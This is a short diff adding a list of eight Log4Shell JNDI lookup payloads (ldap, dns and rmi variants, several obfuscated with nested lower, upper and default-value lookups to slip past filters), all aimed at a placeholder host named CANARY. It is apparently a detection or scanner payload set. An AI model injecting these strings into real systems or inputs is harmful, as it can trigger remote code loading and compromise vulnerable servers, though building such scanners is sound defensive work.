@@ -1,0 +1,8 @@
+${jndi:ldap://CANARY/a}
+${jndi:dns://CANARY/a}
+${jndi:rmi://CANARY/a}
+${${lower:j}ndi:ldap://CANARY/a}
+${${upper:j}ndi:ldap://CANARY/a}
+${${::-j}${::-n}${::-d}${::-i}:ldap://CANARY/a}
+${j${k8s:k5:-ND}i${sd:k5:-:}ldap://CANARY/a}
+${jndi:${lower:l}${lower:d}a${lower:p}://CANARY/a}
